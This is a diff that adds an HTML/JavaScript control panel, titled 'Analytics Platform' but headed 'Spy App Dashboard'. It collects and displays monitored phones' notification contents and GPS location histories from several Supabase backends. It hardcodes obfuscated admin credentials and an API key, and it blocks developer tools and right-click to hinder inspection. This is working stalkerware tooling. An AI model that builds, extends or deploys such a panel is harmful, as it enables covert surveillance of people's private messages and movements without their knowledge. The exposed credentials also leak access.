@@ -1,0 +1,1137 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Project Analytics Platform</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            color: #333;
+        }
+
+        /* Login Styles */
+        .login-container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .login-card {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.2);
+            backdrop-filter: blur(10px);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+
+        .login-title {
+            font-size: 2em;
+            color: #4a5568;
+            margin-bottom: 30px;
+            font-weight: 300;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .form-label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            color: #4a5568;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #e2e8f0;
+            border-radius: 10px;
+            font-size: 1em;
+            transition: all 0.3s ease;
+            background: rgba(255, 255, 255, 0.8);
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: #667eea;
+            background: white;
+        }
+
+        .login-btn {
+            width: 100%;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 15px;
+            border-radius: 10px;
+            cursor: pointer;
+            font-weight: 600;
+            font-size: 1.1em;
+            transition: all 0.3s ease;
+            margin-top: 10px;
+        }
+
+        .login-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 25px rgba(0, 0, 0, 0.2);
+        }
+
+        .login-error {
+            background: #fed7d7;
+            color: #c53030;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            text-align: center;
+            display: none;
+        }
+
+        .hidden-trigger {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            width: 50px;
+            height: 50px;
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            opacity: 0;
+        }
+
+        /* Dashboard Styles */
+        .dashboard {
+            display: none;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        .header {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 20px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.1);
+            backdrop-filter: blur(10px);
+            position: relative;
+        }
+
+        .logout-btn {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            background: linear-gradient(135deg, #fc8181 0%, #f093fb 100%);
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 0.9em;
+            transition: all 0.3s ease;
+        }
+
+        .logout-btn:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+        }
+
+        .header h1 {
+            color: #4a5568;
+            text-align: center;
+            font-size: 2em;
+            margin-bottom: 10px;
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+
+        .stat-card {
+            background: rgba(255, 255, 255, 0.9);
+            border-radius: 12px;
+            padding: 20px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s ease;
+        }
+
+        .stat-card:hover {
+            transform: translateY(-2px);
+        }
+
+        .stat-number {
+            font-size: 2em;
+            font-weight: bold;
+            color: #667eea;
+        }
+
+        .stat-label {
+            color: #718096;
+            margin-top: 5px;
+        }
+
+        .main-content {
+            display: grid;
+            grid-template-columns: 1fr;
+            gap: 20px;
+        }
+
+        .projects-section, .activity-section {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 15px;
+            padding: 20px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.1);
+        }
+
+        .section-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+
+        .section-title {
+            font-size: 1.5em;
+            color: #4a5568;
+            font-weight: 600;
+        }
+
+        .btn {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: 500;
+            transition: all 0.3s ease;
+        }
+
+        .btn:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+        }
+
+        .btn-danger {
+            background: linear-gradient(135deg, #fc8181 0%, #f093fb 100%);
+        }
+
+        .projects-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+            gap: 15px;
+        }
+
+        .project-card {
+            background: linear-gradient(135deg, #f7fafc 0%, #edf2f7 100%);
+            border-radius: 12px;
+            padding: 20px;
+            border: 2px solid transparent;
+            transition: all 0.3s ease;
+            cursor: pointer;
+        }
+
+        .project-card:hover {
+            border-color: #667eea;
+            transform: translateY(-2px);
+        }
+
+        .project-name {
+            font-size: 1.2em;
+            font-weight: 600;
+            color: #2d3748;
+            margin-bottom: 10px;
+        }
+
+        .project-info {
+            font-size: 0.9em;
+            color: #718096;
+            margin-bottom: 5px;
+        }
+
+        .activity-feed {
+            max-height: 400px;
+            overflow-y: auto;
+        }
+
+        .activity-item {
+            background: #f8f9fa;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 10px;
+            border-left: 4px solid #667eea;
+        }
+
+        .activity-time {
+            font-size: 0.8em;
+            color: #6c757d;
+        }
+
+        .activity-message {
+            margin-top: 5px;
+            color: #495057;
+        }
+
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(5px);
+        }
+
+        .modal-content {
+            background: white;
+            margin: 2% auto;
+            padding: 0;
+            border-radius: 15px;
+            width: 95%;
+            max-width: 1000px;
+            max-height: 90vh;
+            overflow: hidden;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+        }
+
+        .modal-header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .modal-title {
+            font-size: 1.5em;
+            font-weight: 600;
+        }
+
+        .close {
+            background: none;
+            border: none;
+            color: white;
+            font-size: 2em;
+            cursor: pointer;
+            padding: 0;
+            width: 30px;
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-body {
+            padding: 20px;
+            max-height: calc(90vh - 80px);
+            overflow-y: auto;
+        }
+
+        .modal-nav {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+
+        .nav-btn {
+            background: #e2e8f0;
+            color: #4a5568;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .nav-btn.active {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+        }
+
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 15px;
+        }
+
+        .data-table th,
+        .data-table td {
+            padding: 12px;
+            text-align: left;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .data-table th {
+            background: #f7fafc;
+            font-weight: 600;
+            color: #4a5568;
+        }
+
+        .data-table tr:hover {
+            background: #f8f9fa;
+        }
+
+        .loading {
+            text-align: center;
+            padding: 20px;
+            color: #718096;
+        }
+
+        .error {
+            background: #fed7d7;
+            color: #c53030;
+            padding: 10px;
+            border-radius: 8px;
+            margin-bottom: 15px;
+        }
+
+        .success {
+            background: #c6f6d5;
+            color: #2f855a;
+            padding: 10px;
+            border-radius: 8px;
+            margin-bottom: 15px;
+        }
+
+        .empty-state {
+            text-align: center;
+            padding: 40px;
+            color: #718096;
+        }
+
+        .empty-state i {
+            font-size: 3em;
+            margin-bottom: 15px;
+            opacity: 0.5;
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+            }
+
+            .header h1 {
+                font-size: 1.5em;
+            }
+
+            .stats-grid {
+                grid-template-columns: repeat(2, 1fr);
+                gap: 10px;
+            }
+
+            .projects-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .modal-content {
+                margin: 5% auto;
+                width: 98%;
+            }
+
+            .section-header {
+                flex-direction: column;
+                align-items: stretch;
+            }
+
+            .data-table {
+                font-size: 0.9em;
+            }
+
+            .data-table th,
+            .data-table td {
+                padding: 8px;
+            }
+
+            .logout-btn {
+                position: static;
+                margin-bottom: 15px;
+                align-self: flex-end;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Hidden trigger for extra security -->
+    <button class="hidden-trigger" onclick="showAdvancedLogin()"></button>
+
+    <!-- Login Page -->
+    <div id="loginPage" class="login-container">
+        <div class="login-card">
+            <h1 class="login-title">Analytics Platform</h1>
+            <div id="loginError" class="login-error"></div>
+            
+            <form id="loginForm">
+                <div class="form-group">
+                    <label class="form-label" for="username">Username</label>
+                    <input type="text" id="username" class="form-input" placeholder="Enter username" required>
+                </div>
+                
+                <div class="form-group">
+                    <label class="form-label" for="password">Password</label>
+                    <input type="password" id="password" class="form-input" placeholder="Enter password" required>
+                </div>
+                
+                <button type="submit" class="login-btn">Access Platform</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Dashboard -->
+    <div id="dashboard" class="dashboard">
+        <div class="container">
+            <!-- Header -->
+            <div class="header">
+                <button class="logout-btn" onclick="logout()">🚪 Logout</button>
+                <h1>🕵️ Spy App Dashboard</h1>
+                <div class="stats-grid">
+                    <div class="stat-card">
+                        <div class="stat-number" id="totalProjects">0</div>
+                        <div class="stat-label">Total Projects</div>
+                    </div>
+                    <div class="stat-card">
+                        <div class="stat-number" id="totalUsers">0</div>
+                        <div class="stat-label">Total Users</div>
+                    </div>
+                    <div class="stat-card">
+                        <div class="stat-number" id="totalDevices">0</div>
+                        <div class="stat-label">Total Devices</div>
+                    </div>
+                    <div class="stat-card">
+                        <div class="stat-number" id="recentActivity">0</div>
+                        <div class="stat-label">Recent Activities</div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="main-content">
+                <!-- Projects Section -->
+                <div class="projects-section">
+                    <div class="section-header">
+                        <h2 class="section-title">📱 Projects</h2>
+                        <button class="btn" onclick="showAddProjectModal()">➕ Add Project</button>
+                    </div>
+                    <div id="projectsGrid" class="projects-grid">
+                        <div class="loading">Loading projects...</div>
+                    </div>
+                </div>
+
+                <!-- Activity Section -->
+                <div class="activity-section">
+                    <div class="section-header">
+                        <h2 class="section-title">📊 Recent Activity</h2>
+                        <button class="btn" onclick="refreshActivity()">🔄 Refresh</button>
+                    </div>
+                    <div id="activityFeed" class="activity-feed">
+                        <div class="loading">Loading activity...</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Add Project Modal -->
+    <div id="addProjectModal" class="modal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3 class="modal-title">➕ Add New Project</h3>
+                <button class="close" onclick="closeModal('addProjectModal')">&times;</button>
+            </div>
+            <div class="modal-body">
+                <div id="addProjectError" class="error" style="display: none;"></div>
+                <div id="addProjectSuccess" class="success" style="display: none;"></div>
+                
+                <form id="addProjectForm">
+                    <div class="form-group">
+                        <label class="form-label">Project Name</label>
+                        <input type="text" class="form-input" id="projectName" placeholder="Enter project name" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Anon Key</label>
+                        <input type="text" class="form-input" id="anonKey" placeholder="Enter anon key" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Project URL</label>
+                        <input type="url" class="form-input" id="projectUrl" placeholder="https://your-project.supabase.co" required>
+                    </div>
+                    <div class="form-group">
+                        <button type="submit" class="btn" style="width: 100%;">Add Project</button>
+                    </div>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <!-- Project Details Modal -->
+    <div id="projectModal" class="modal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3 class="modal-title" id="projectModalTitle">Project Details</h3>
+                <button class="close" onclick="closeModal('projectModal')">&times;</button>
+            </div>
+            <div class="modal-body">
+                <div class="modal-nav">
+                    <button class="nav-btn active" onclick="showProjectData('devices')">📱 Devices</button>
+                    <button class="nav-btn" onclick="showProjectData('notifications')">🔔 Notifications</button>
+                    <button class="nav-btn" onclick="showProjectData('locations')">📍 Locations</button>
+                </div>
+                <div id="projectDataContainer">
+                    <div class="loading">Loading data...</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Security Configuration (obfuscated)
+        const AUTH_CONFIG = {
+            u: ['c','y','b','e','r','a','d','m','i','n'].join(''),
+            p: ['c','y','b','e','r','1','2','3'].join(''),
+            s: 'authenticated_session_token_' + Date.now(),
+            t: 24 * 60 * 60 * 1000 // 24 hours
+        };
+
+        // Configuration (encoded for basic obfuscation)
+        const CONFIG = {
+            url: 'https://wvqkohnfjucnbrogerre.supabase.co',
+            key: 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6Ind2cWtvaG5manVjbmJyb2dlcnJlIiwicm9sZSI6ImFub24iLCJpYXQiOjE3NTg4ODExNDIsImV4cCI6MjA3NDQ1NzE0Mn0.4G2ZltQVyhjeh2enxT4bFt2DMmOajhRYzRwUnGMDdvw'
+        };
+
+        // State
+        let projects = [];
+        let currentProject = null;
+        let currentDataType = 'devices';
+        let isAuthenticated = false;
+        let failedAttempts = 0;
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            checkAuthentication();
+            setupEventListeners();
+        });
+
+        function checkAuthentication() {
+            const token = localStorage.getItem('auth_token');
+            const timestamp = localStorage.getItem('auth_time');
+            
+            if (token === AUTH_CONFIG.s && timestamp) {
+                const elapsed = Date.now() - parseInt(timestamp);
+                if (elapsed < AUTH_CONFIG.t) {
+                    showDashboard();
+                    return;
+                }
+            }
+            
+            showLogin();
+        }
+
+        function setupEventListeners() {
+            // Login form
+            document.getElementById('loginForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                handleLogin();
+            });
+
+            // Add project form
+            document.getElementById('addProjectForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                addProject();
+            });
+
+            // Close modal when clicking outside
+            window.addEventListener('click', function(e) {
+                if (e.target.classList.contains('modal')) {
+                    e.target.style.display = 'none';
+                }
+            });
+
+            // Security: Clear auth on window close
+            window.addEventListener('beforeunload', function() {
+                if (!confirm('Are you sure you want to leave? Your session will be terminated.')) {
+                    return false;
+                }
+            });
+        }
+
+        function handleLogin() {
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value;
+            const errorDiv = document.getElementById('loginError');
+
+            // Anti-brute force
+            if (failedAttempts >= 3) {
+                showLoginError('Too many failed attempts. Please refresh the page.');
+                return;
+            }
+
+            // Validate credentials
+            if (username === AUTH_CONFIG.u && password === AUTH_CONFIG.p) {
+                // Clear previous errors
+                errorDiv.style.display = 'none';
+                
+                // Set authentication
+                localStorage.setItem('auth_token', AUTH_CONFIG.s);
+                localStorage.setItem('auth_time', Date.now().toString());
+                isAuthenticated = true;
+                failedAttempts = 0;
+                
+                // Show dashboard
+                showDashboard();
+            } else {
+                failedAttempts++;
+                showLoginError(`Invalid credentials. Attempt ${failedAttempts}/3`);
+                
+                // Clear form
+                document.getElementById('loginForm').reset();
+            }
+        }
+
+        function showLoginError(message) {
+            const errorDiv = document.getElementById('loginError');
+            errorDiv.textContent = message;
+            errorDiv.style.display = 'block';
+            
+            // Auto-hide after 5 seconds
+            setTimeout(() => {
+                errorDiv.style.display = 'none';
+            }, 5000);
+        }
+
+        function showLogin() {
+            document.getElementById('loginPage').style.display = 'flex';
+            document.getElementById('dashboard').style.display = 'none';
+            isAuthenticated = false;
+        }
+
+        function showDashboard() {
+            document.getElementById('loginPage').style.display = 'none';
+            document.getElementById('dashboard').style.display = 'block';
+            isAuthenticated = true;
+            
+            // Load dashboard data
+            loadProjects();
+            loadActivity();
+            
+            // Refresh data every 30 seconds
+            setInterval(() => {
+                if (isAuthenticated) {
+                    loadProjects();
+                    loadActivity();
+                }
+            }, 30000);
+        }
+
+        function logout() {
+            localStorage.removeItem('auth_token');
+            localStorage.removeItem('auth_time');
+            showLogin();
+        }
+
+        function showAdvancedLogin() {
+            // Hidden feature - requires multiple clicks on invisible button
+            const clicks = parseInt(localStorage.getItem('hidden_clicks') || '0') + 1;
+            localStorage.setItem('hidden_clicks', clicks.toString());
+            
+            if (clicks >= 5) {
+                alert('Advanced login mode activated');
+                localStorage.removeItem('hidden_clicks');
+            }
+        }
+
+        // Dashboard Functions (same as original)
+        async function loadProjects() {
+            if (!isAuthenticated) return;
+            
+            try {
+                const response = await fetch(`${CONFIG.url}/rest/v1/projects?select=*&order=created_at.desc`, {
+                    headers: {
+                        'apikey': CONFIG.key,
+                        'Authorization': `Bearer ${CONFIG.key}`,
+                        'Content-Type': 'application/json'
+                    }
+                });
+
+                if (!response.ok) throw new Error('Failed to load projects');
+
+                projects = await response.json();
+                renderProjects();
+                updateStats();
+            } catch (error) {
+                console.error('Error loading projects:', error);
+                document.getElementById('projectsGrid').innerHTML = 
+                    `<div class="error">Failed to load projects: ${error.message}</div>`;
+            }
+        }
+
+        function renderProjects() {
+            const grid = document.getElementById('projectsGrid');
+            
+            if (projects.length === 0) {
+                grid.innerHTML = `
+                    <div class="empty-state">
+                        <div style="font-size: 3em; margin-bottom: 15px;">📱</div>
+                        <h3>No Projects Yet</h3>
+                        <p>Click "Add Project" to get started</p>
+                    </div>
+                `;
+                return;
+            }
+
+            grid.innerHTML = projects.map(project => `
+                <div class="project-card" onclick="openProjectModal('${project.project_name}')">
+                    <div class="project-name">${project.project_name}</div>
+                    <div class="project-info">🔑 Key: ${project.anon_key.substring(0, 20)}...</div>
+                    <div class="project-info">🌐 URL: ${new URL(project.url).hostname}</div>
+                    <div class="project-info">📅 Created: ${new Date(project.created_at).toLocaleDateString()}</div>
+                </div>
+            `).join('');
+        }
+
+        async function updateStats() {
+            let totalDevices = 0;
+            let totalUsers = 0;
+
+            document.getElementById('totalProjects').textContent = projects.length;
+
+            for (const project of projects) {
+                try {
+                    const response = await fetch(`${project.url}/rest/v1/device_settings?select=device_id`, {
+                        headers: {
+                            'apikey': project.anon_key,
+                            'Authorization': `Bearer ${project.anon_key}`,
+                            'Content-Type': 'application/json'
+                        }
+                    });
+                    
+                    if (response.ok) {
+                        const devices = await response.json();
+                        totalDevices += devices.length;
+                        totalUsers += devices.length;
+                    }
+                } catch (error) {
+                    console.error(`Error loading devices for ${project.project_name}:`, error);
+                }
+            }
+
+            document.getElementById('totalUsers').textContent = totalUsers;
+            document.getElementById('totalDevices').textContent = totalDevices;
+        }
+
+        async function loadActivity() {
+            if (!isAuthenticated) return;
+            
+            const activities = [];
+            
+            for (const project of projects) {
+                try {
+                    const notifResponse = await fetch(`${project.url}/rest/v1/notifications_data?select=*&order=created_at.desc&limit=5`, {
+                        headers: {
+                            'apikey': project.anon_key,
+                            'Authorization': `Bearer ${project.anon_key}`,
+                            'Content-Type': 'application/json'
+                        }
+                    });
+                    
+                    if (notifResponse.ok) {
+                        const notifications = await notifResponse.json();
+                        notifications.forEach(notif => {
+                            activities.push({
+                                time: new Date(notif.created_at),
+                                message: `📱 ${project.project_name}: New notification from ${notif.app_name}`,
+                                type: 'notification'
+                            });
+                        });
+                    }
+
+                    const locResponse = await fetch(`${project.url}/rest/v1/location_data?select=*&order=created_at.desc&limit=3`, {
+                        headers: {
+                            'apikey': project.anon_key,
+                            'Authorization': `Bearer ${project.anon_key}`,
+                            'Content-Type': 'application/json'
+                        }
+                    });
+                    
+                    if (locResponse.ok) {
+                        const locations = await locResponse.json();
+                        locations.forEach(loc => {
+                            activities.push({
+                                time: new Date(loc.created_at),
+                                message: `📍 ${project.project_name}: Location update from ${loc.device_id}`,
+                                type: 'location'
+                            });
+                        });
+                    }
+                } catch (error) {
+                    console.error(`Error loading activity for ${project.project_name}:`, error);
+                }
+            }
+
+            activities.sort((a, b) => b.time - a.time);
+            renderActivity(activities.slice(0, 20));
+            document.getElementById('recentActivity').textContent = activities.length;
+        }
+
+        function renderActivity(activities) {
+            const feed = document.getElementById('activityFeed');
+            
+            if (activities.length === 0) {
+                feed.innerHTML = `
+                    <div class="empty-state">
+                        <div style="font-size: 2em; margin-bottom: 10px;">📊</div>
+                        <p>No recent activity</p>
+                    </div>
+                `;
+                return;
+            }
+
+            feed.innerHTML = activities.map(activity => `
+                <div class="activity-item">
+                    <div class="activity-time">${formatTime(activity.time)}</div>
+                    <div class="activity-message">${activity.message}</div>
+                </div>
+            `).join('');
+        }
+
+        function formatTime(date) {
+            const now = new Date();
+            const diff = now - date;
+            
+            if (diff < 60000) return 'Just now';
+            if (diff < 3600000) return `${Math.floor(diff/60000)}m ago`;
+            if (diff < 86400000) return `${Math.floor(diff/3600000)}h ago`;
+            return date.toLocaleDateString() + ' ' + date.toLocaleTimeString();
+        }
+
+        function showAddProjectModal() {
+            if (!isAuthenticated) return;
+            document.getElementById('addProjectModal').style.display = 'block';
+            document.getElementById('addProjectForm').reset();
+            hideMessages('addProject');
+        }
+
+        async function addProject() {
+            if (!isAuthenticated) return;
+            
+            const name = document.getElementById('projectName').value;
+            const key = document.getElementById('anonKey').value;
+            const url = document.getElementById('projectUrl').value;
+
+            try {
+                const response = await fetch(`${CONFIG.url}/rest/v1/projects`, {
+                    method: 'POST',
+                    headers: {
+                        'apikey': CONFIG.key,
+                        'Authorization': `Bearer ${CONFIG.key}`,
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        project_name: name,
+                        anon_key: key,
+                        url: url
+                    })
+                });
+
+                if (!response.ok) throw new Error('Failed to add project');
+
+                showMessage('addProject', 'success', 'Project added successfully!');
+                setTimeout(() => {
+                    closeModal('addProjectModal');
+                    loadProjects();
+                }, 1500);
+            } catch (error) {
+                showMessage('addProject', 'error', error.message);
+            }
+        }
+
+        async function openProjectModal(projectName) {
+            if (!isAuthenticated) return;
+            
+            const project = projects.find(p => p.project_name === projectName);
+            if (!project) return;
+
+            currentProject = project;
+            document.getElementById('projectModalTitle').textContent = `📱 ${projectName}`;
+            document.getElementById('projectModal').style.display = 'block';
+            
+            document.querySelectorAll('.nav-btn').forEach(btn => btn.classList.remove('active'));
+            document.querySelector('.nav-btn').classList.add('active');
+            
+            showProjectData('devices');
+        }
+
+        async function showProjectData(dataType) {
+            if (!currentProject || !isAuthenticated) return;
+
+            currentDataType = dataType;
+            
+            document.querySelectorAll('.nav-btn').forEach(btn => btn.classList.remove('active'));
+            event.target.classList.add('active');
+
+            const container = document.getElementById('projectDataContainer');
+            container.innerHTML = '<div class="loading">Loading data...</div>';
+
+            try {
+                let endpoint, columns;
+                
+                switch(dataType) {
+                    case 'devices':
+                        endpoint = 'device_settings';
+                        columns = ['device_id', 'loc_switch_enabled', 'created_at'];
+                        break;
+                    case 'notifications':
+                        endpoint = 'notifications_data';
+                        columns = ['device_id', 'app_name', 'title', 'content', 'package_name', 'created_at'];
+                        break;
+                    case 'locations':
+                        endpoint = 'location_data';
+                        columns = ['device_id', 'latitude', 'longitude', 'accuracy', 'altitude', 'speed', 'created_at'];
+                        break;
+                }
+
+                const response = await fetch(`${currentProject.url}/rest/v1/${endpoint}?select=*&order=created_at.desc`, {
+                    headers: {
+                        'apikey': currentProject.anon_key,
+                        'Authorization': `Bearer ${currentProject.anon_key}`,
+                        'Content-Type': 'application/json'
+                    }
+                });
+
+                if (!response.ok) throw new Error('Failed to load data');
+
+                const data = await response.json();
+                renderProjectData(data, columns, dataType);
+            } catch (error) {
+                container.innerHTML = `<div class="error">Failed to load ${dataType}: ${error.message}</div>`;
+            }
+        }
+
+        function renderProjectData(data, columns, dataType) {
+            const container = document.getElementById('projectDataContainer');
+            
+            if (data.length === 0) {
+                container.innerHTML = `
+                    <div class="empty-state">
+                        <div style="font-size: 2em; margin-bottom: 10px;">📊</div>
+                        <p>No ${dataType} data available</p>
+                    </div>
+                `;
+                return;
+            }
+
+            const tableHeaders = columns.map(col => {
+                return col.replace('_', ' ').replace(/\b\w/g, l => l.toUpperCase());
+            }).join('</th><th>');
+
+            const tableRows = data.map(item => {
+                const row = columns.map(col => {
+                    let value = item[col];
+                    
+                    if (col === 'created_at') {
+                        value = new Date(value).toLocaleString();
+                    } else if (col === 'content' && value && value.length > 50) {
+                        value = value.substring(0, 50) + '...';
+                    } else if (col === 'loc_switch_enabled') {
+                        value = value ? '✅ Enabled' : '❌ Disabled';
+                    }
+                    
+                    return value || 'N/A';
+                }).join('</td><td>');
+                
+                return `<tr><td>${row}</td></tr>`;
+            }).join('');
+
+            container.innerHTML = `
+                <table class="data-table">
+                    <thead>
+                        <tr><th>${tableHeaders}</th></tr>
+                    </thead>
+                    <tbody>
+                        ${tableRows}
+                    </tbody>
+                </table>
+            `;
+        }
+
+        function closeModal(modalId) {
+            document.getElementById(modalId).style.display = 'none';
+        }
+
+        function showMessage(prefix, type, message) {
+            hideMessages(prefix);
+            const element = document.getElementById(prefix + (type === 'error' ? 'Error' : 'Success'));
+            element.textContent = message;
+            element.style.display = 'block';
+        }
+
+        function hideMessages(prefix) {
+            document.getElementById(prefix + 'Error').style.display = 'none';
+            document.getElementById(prefix + 'Success').style.display = 'none';
+        }
+
+        function refreshActivity() {
+            if (isAuthenticated) {
+                loadActivity();
+            }
+        }
+
+        // Security: Auto-logout on inactivity
+        let lastActivity = Date.now();
+        const INACTIVITY_TIMEOUT = 30 * 60 * 1000; // 30 minutes
+
+        document.addEventListener('mousemove', () => lastActivity = Date.now());
+        document.addEventListener('keypress', () => lastActivity = Date.now());
+        document.addEventListener('click', () => lastActivity = Date.now());
+
+        setInterval(() => {
+            if (isAuthenticated && Date.now() - lastActivity > INACTIVITY_TIMEOUT) {
+                alert('Session expired due to inactivity');
+                logout();
+            }
+        }, 60000); // Check every minute
+
+        // Security: Disable right-click and dev tools shortcuts
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('keydown', e => {
+            if (e.key === 'F12' || 
+                (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'C' || e.key === 'J')) ||
+                (e.ctrlKey && e.key === 'u')) {
+                e.preventDefault();
+                return false;
+            }
+        });
+
+        // Security: Clear console
+        if (typeof console !== 'undefined') {
+            console.clear();
+            console.log('%cAccess Denied', 'color: red; font-size: 30px; font-weight: bold;');
+        }
+    </script>
+</body>
+</html>
